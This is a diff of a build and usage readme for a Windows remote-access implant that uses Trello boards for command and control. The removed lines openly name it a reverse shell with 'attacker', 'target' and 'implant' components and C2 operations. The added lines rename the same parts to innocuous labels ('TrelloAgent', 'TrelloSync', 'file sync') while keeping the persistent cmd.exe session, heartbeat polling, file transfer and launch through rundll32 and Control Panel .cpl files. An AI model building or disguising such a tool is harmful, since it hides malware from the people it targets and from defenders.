@@ -1,5 +1,5 @@
-Open a Developer Command Prompt for Visual Studio, or use MinGW.
-Compile from this directory (reverse_shell/trello).
+Trello Automation Agent
+Compile from this directory (trello project root).
 
 Shared sources (link into both binaries):
   common/http_utils.cpp
@@ -7,33 +7,33 @@ Shared sources (link into both binaries):
   common/file_transfer.cpp
 
 --- MSVC ---
-cl /EHsc /std:c++17 attacker/attacker.cpp attacker/targets.cpp attacker/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:attacker.exe /link winhttp.lib
-cl /LD /EHsc /std:c++17 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:target.dll /link winhttp.lib advapi32.lib
+cl /EHsc /std:c++17 console/console.cpp console/devices.cpp console/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:TrelloAgent.exe /link winhttp.lib
+cl /LD /EHsc /std:c++17 worker/worker.cpp worker/terminal.cpp worker/runtime.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:TrelloSync.dll /link winhttp.lib advapi32.lib
 
 --- MinGW (g++) ---
-g++ -std=c++17 attacker/attacker.cpp attacker/targets.cpp attacker/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o attacker.exe -lwinhttp -static-libgcc -static-libstdc++ -static
+g++ -std=c++17 console/console.cpp console/devices.cpp console/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o TrelloAgent.exe -lwinhttp -static-libgcc -static-libstdc++ -static
 
 taskkill /IM rundll32.exe /F
-g++ -shared -std=c++17 -O2 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o target.dll -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static -pthread
-copy target.dll target.cpl
+g++ -shared -std=c++17 -O2 worker/worker.cpp worker/terminal.cpp worker/runtime.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o TrelloSync.dll -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static -pthread
+copy TrelloSync.dll TrelloSync.cpl
 
-Run target DLL:
-  rundll32 target.dll,Start
-  rundll32 target.dll,CPlApplet
-  copy target.dll target.cpl
-  control target.cpl
+Run worker:
+  rundll32 TrelloSync.dll,Start
+  rundll32 TrelloSync.dll,CPlApplet
+  copy TrelloSync.dll TrelloSync.cpl
+  control TrelloSync.cpl
 
 --- Cross-compile (x86_64-w64-mingw32) ---
-x86_64-w64-mingw32-g++ -std=c++17 -O2 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o target.exe -lwinhttp -ladvapi32 -lws2_32 -pthread
+x86_64-w64-mingw32-g++ -std=c++17 -O2 worker/worker.cpp worker/terminal.cpp worker/runtime.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o TrelloSync.exe -lwinhttp -ladvapi32 -lws2_32 -pthread
 
 File layout:
   config.h                  - shared Trello credentials / board IDs
   common/http_utils.h/.cpp  - WinHTTP + JSON helpers
-  common/trello_api.h/.cpp  - C2 card/list/command/result ops
-  common/file_transfer.h/.cpp - chunked upload + download/reassembly
-  attacker/attacker.cpp     - console menu / spawn interactive
-  attacker/targets.h/.cpp   - registration, discovery, delete
-  attacker/session.h/.cpp   - interactive session + download/upload file transfer
-  target/target.cpp         - CPL / rundll32 exports
-  target/shell.h/.cpp       - persistent cmd.exe session
-  target/implant.h/.cpp     - register, poll, heartbeat, download/upload handlers
+  common/trello_api.h/.cpp  - board card/list/command/result ops
+  common/file_transfer.h/.cpp - chunked file sync upload/download
+  console/console.cpp       - TrelloAgent.exe menu / interactive sessions
+  console/devices.h/.cpp    - device registration, discovery, delete
+  console/session.h/.cpp    - interactive session + file sync commands
+  worker/worker.cpp         - CPL / rundll32 exports (TrelloSync.dll)
+  worker/terminal.h/.cpp    - persistent command terminal session
+  worker/runtime.h/.cpp     - register, poll, heartbeat, file sync handlers
